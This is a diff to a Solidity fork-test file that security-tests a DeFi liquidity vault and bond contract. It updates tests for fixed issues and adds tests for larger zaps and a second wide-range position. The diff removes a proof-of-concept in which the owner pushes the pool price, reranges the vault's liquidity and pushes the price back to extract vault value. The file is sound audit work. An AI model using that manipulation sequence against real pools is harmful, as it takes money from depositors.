@@ -108,7 +108,7 @@ contract ReactorAttacks2Fork is ReactorsForkTest {
         vm.startPrank(owner);
         uint256 id = _mintTo(k, 228_000, 232_800, 1e13, address(rv)); // owner seeds a tiny position
         vm.expectRevert(ReactorVault.BadReactor.selector); // fixed 9 Dec: pools with a hook are refused
-        rv.setPosition(1, id, OKLO);
+        rv.addPosition(1, id, OKLO);
         vm.stopPrank();
     }
 
@@ -126,105 +126,58 @@ contract ReactorAttacks2Fork is ReactorsForkTest {
         IPosmFull(POSM).modifyLiquidities(abi.encode(abi.encodePacked(uint8(0x01), uint8(0x11)), params), block.timestamp);
         IPosmFull(POSM).transferFrom(owner, address(rv), id);
         vm.expectRevert(ReactorVault.BadSetting.selector); // fixed 9 Dec: empty positions are refused
-        rv.setPosition(1, id, OKLO);
+        rv.addPosition(1, id, OKLO);
         vm.stopPrank();
     }
 
-    /// FINDING: the owner (or anyone the owner colludes with) moves the pool, reranges into a narrow range at the moved
-    /// price inside a window it chose itself, and moves the pool back through the new range. No swap in rerange, no
-    /// router: still an extraction of vault value.
-    function test_Open_OwnerExtractsViaPushRerangePushBack() public {
-        _ownerTokens();
-        Pusher p = new Pusher(); // deployed by this test: pays from / to address(this)
-        vm.startPrank(POOL_MANAGER);
-        IERC20(USDG).transfer(address(this), 50_000e6);
-        IERC20(USDG).transfer(alice, 20_000e6);
-        IERC20(NNE).transfer(alice, 250e18);
-        IERC20(NNE).transfer(address(this), 300e18);
-        vm.stopPrank();
-        IERC20(USDG).approve(address(p), type(uint256).max);
-        IERC20(NNE).approve(address(p), type(uint256).max);
-        // the vault grows through bonds (what it is for): ~50x today's position
-        vm.prank(owner);
-        bonds.setLimits(1_000_000e18, 1_000_000e6);
-        vm.prank(keeper);
-        bonds.setPrices(0.01e18, nnePrice, 1e6, 1e6, 1e6);
+    /// Was: the 2% check after the zap's swap meant a zap could only swap ~$5 in this thin pool. Now a ~$40 swap
+    /// (moving the pool well over 2%) bonds fine, credited at the keeper-price value of the liquidity.
+    function test_Attack_BigZapNowBonds() public {
+        bytes[] memory params = new bytes[](3);
+        params[0] = abi.encode(
+            ExactOutputSingleParams(PoolKey(USDG, NNE, 10_000, 100, address(0)), true, 5e18, 80e6, 0, "")
+        );
+        params[1] = abi.encode(USDG, uint256(80e6));
+        params[2] = abi.encode(NNE, address(bonds), uint256(0));
+        bytes[] memory inputs = new bytes[](1);
+        inputs[0] = abi.encode(abi.encodePacked(uint8(0x08), uint8(0x0c), uint8(0x0e)), params);
         vm.prank(alice);
-        bonds.bondWithLiquidity(0, 250e18, 20_000e6, posLiquidity * 50, 0, block.timestamp);
-        uint256 wf0 = IERC20(USDG).balanceOf(WELFARE_FUND) + IERC20(NNE).balanceOf(WELFARE_FUND) * nnePrice / 1e18;
-
-        (uint160 s0, int24 t0,,) = IStateView(STATE_VIEW).getSlot0(NNE_POOL_ID);
-        uint256 val0 = _vaultValueAt(nnePrice);
-        uint256 me0 = IERC20(USDG).balanceOf(address(this)) + IERC20(NNE).balanceOf(address(this)) * nnePrice / 1e18;
-
-        // 1. push NNE up ~30% (USDG in, NNE out => sqrtP down)
-        uint160 target = uint160(uint256(s0) * vm.envOr("PUSH", uint256(816)) / 1000); // 816 = 1/sqrt(1.5): NNE +50%
-        p.push(true, target);
-        (uint160 s1, int24 t1,,) = IStateView(STATE_VIEW).getSlot0(NNE_POOL_ID);
-
-        // 2. rerange into [t1, t0] at the pushed price: window = the pushed price itself
-        int24 tl = (t1 / 100) * 100;
-        int24 tu = ((t0 / 100) + 1) * 100;
-        uint128 liq = _maxLiq(tl, tu, s1);
-        vm.prank(owner);
-        rv.rerange(0, tl, tu, liq, s1, s1, block.timestamp);
-
-        // 3. push back to the original price through the new narrow range
-        p.push(false, s0);
-
-        uint256 val1 = _vaultValueAt(nnePrice);
-        uint256 me1 = IERC20(USDG).balanceOf(address(this)) + IERC20(NNE).balanceOf(address(this)) * nnePrice / 1e18;
-        console2.log("vault value before (USDG)", val0);
-        console2.log("vault value after  (USDG)", val1);
-        console2.log("attacker P&L (USDG, signed +)", me1 > me0 ? me1 - me0 : 0);
-        console2.log("attacker loss (USDG)", me0 > me1 ? me0 - me1 : 0);
-        uint256 wf1 = IERC20(USDG).balanceOf(WELFARE_FUND) + IERC20(NNE).balanceOf(WELFARE_FUND) * nnePrice / 1e18;
-        vm.prank(owner);
-        rv.collectFees(0);
-        wf1 = IERC20(USDG).balanceOf(WELFARE_FUND) + IERC20(NNE).balanceOf(WELFARE_FUND) * nnePrice / 1e18;
-        console2.log("welfare fund fees gained (USDG)", wf1 - wf0);
-        assertLt(val1, val0 * 95 / 100, "vault lost >5%");
-        assertGt(me1, me0, "attacker profits");
+        bonds.bondWithUsdg(0, 150e6, ReactorBonds.Swap(hex"10", inputs, 5e18), posLiquidity, 0, block.timestamp);
+        console2.log("pool / keeper after the zap", bonds.poolPrice(0), nnePrice);
+        assertEq(bonds.notes(alice)[0].amount, bonds.quote(bonds.liquidityValue(0, NNE_POSITION, posLiquidity)));
     }
 
-    function _maxLiq(int24 tl, int24 tu, uint160 s) internal returns (uint128 best) {
-        uint128 lo = 1;
-        uint128 hi = 1e30;
-        for (uint256 i; i < 110 && lo < hi; i++) {
-            uint128 mid = lo + (hi - lo + 1) / 2;
-            uint256 snap = vm.snapshotState();
-            vm.prank(owner);
-            (bool ok,) = address(rv).call(
-                abi.encodeCall(ReactorVault.rerange, (0, tl, tu, mid, s, s, block.timestamp))
-            );
-            vm.revertToState(snap);
-            if (ok) lo = mid;
-            else hi = mid - 1;
-        }
-        best = lo;
-    }
+    /// The decided launch range, $4-$80 per NNE (ticks 232500-262500), minted on the live pool and added as a
+    /// second NNE position: bonds go to it, redemptions take from both.
+    function test_WideRangePositionAdded() public {
+        vm.startPrank(POOL_MANAGER);
+        IERC20(USDG).transfer(owner, 1_000e6);
+        IERC20(NNE).transfer(owner, 100e18);
+        vm.stopPrank();
+        vm.startPrank(owner);
+        IERC20(USDG).approve(PERMIT2, type(uint256).max);
+        IERC20(NNE).approve(PERMIT2, type(uint256).max);
+        IPermit2Full(PERMIT2).approve(USDG, POSM, type(uint160).max, type(uint48).max);
+        IPermit2Full(PERMIT2).approve(NNE, POSM, type(uint160).max, type(uint48).max);
+        IPM4.Key memory k = IPM4.Key(USDG, NNE, 10_000, 100, address(0));
+        uint256 id = _mintTo(k, 232_500, 262_500, posLiquidity, address(rv));
+        rv.addPosition(0, id, NNE);
+        vm.stopPrank();
+        assertEq(rv.positionOf(0), id);
+        assertEq(rv.positions(0).length, 2);
 
-    /// Value of everything the vault holds (positions taken out) at a USDG-per-NNE price; state is restored.
-    function _vaultValueAt(uint256 px) internal returns (uint256 v) {
-        uint256 snap = vm.snapshotState();
-        (uint160 s,,,) = IStateView(STATE_VIEW).getSlot0(NNE_POOL_ID);
-        vm.prank(owner);
-        rv.rerange(0, 238_300, 262_200, 1, s, s, block.timestamp);
-        v = IERC20(USDG).balanceOf(address(rv)) + IERC20(NNE).balanceOf(address(rv)) * px / 1e18;
-        vm.revertToState(snap);
-    }
+        vm.prank(alice);
+        bonds.bondWithLiquidity(0, 5e18, 50e6, posLiquidity / 2, 0, block.timestamp);
+        assertEq(IPositionManager(POSM).getPositionLiquidity(id), posLiquidity + posLiquidity / 2, "bond went to the new one");
 
-    /// How much USDG a zap can swap in the live reactor pool before the 2% pool check refuses the bond.
-    function test_Open_ZapHeadroomInThinPool() public {
-        Pusher p = new Pusher();
-        vm.prank(POOL_MANAGER);
-        IERC20(USDG).transfer(address(this), 50_000e6);
-        IERC20(USDG).approve(address(p), type(uint256).max);
-        (uint160 s0,,,) = IStateView(STATE_VIEW).getSlot0(NNE_POOL_ID);
-        uint256 u0 = IERC20(USDG).balanceOf(address(this));
-        p.push(true, uint160(uint256(s0) * 990_100 / 1_000_000)); // NNE +2% (sqrt 1/1.0202)
-        console2.log("USDG to move NNE/USDG pool +2%", u0 - IERC20(USDG).balanceOf(address(this)));
-        console2.log("pool price now / keeper", bonds.poolPrice(0), nnePrice);
+        uint128 old0 = IPositionManager(POSM).getPositionLiquidity(NNE_POSITION);
+        uint128 new0 = IPositionManager(POSM).getPositionLiquidity(id);
+        address[] memory toks = new address[](1); // the fund vault refuses an empty token list
+        toks[0] = NNE;
+        vm.prank(bob);
+        rv.redeem(1_000_000e18, toks, new uint256[](1), [uint256(0), 0, 0], block.timestamp);
+        assertLt(IPositionManager(POSM).getPositionLiquidity(NNE_POSITION), old0, "old one paid out");
+        assertLt(IPositionManager(POSM).getPositionLiquidity(id), new0, "new one paid out");
     }
 }
 
